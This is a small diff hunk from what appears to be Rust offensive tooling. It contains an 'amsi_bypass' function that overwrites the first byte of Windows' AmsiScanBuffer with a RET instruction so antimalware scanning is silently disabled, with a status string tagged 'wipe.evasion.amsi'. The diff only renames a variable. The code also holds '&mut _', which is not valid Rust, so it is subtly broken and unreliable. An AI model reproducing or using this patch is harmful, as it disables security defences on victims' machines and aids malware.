@@ -21,7 +21,7 @@ pub fn amsi_bypass() -> Result<String, String> {
     }
     unsafe { core::ptr::write_volatile(scan as *mut u8, 0xC3); }
     let _dummy = 0u32;
-    let _ = unsafe { VirtualProtect(scan as *mut c_void, 1, old, &mut _) };
+    let _dummy2 = unsafe { VirtualProtect(scan as *mut c_void, 1, old, &mut _) };
     Ok("wipe.evasion.amsi: AmsiScanBuffer blunted (first byte RET)".to_string())
 }
 
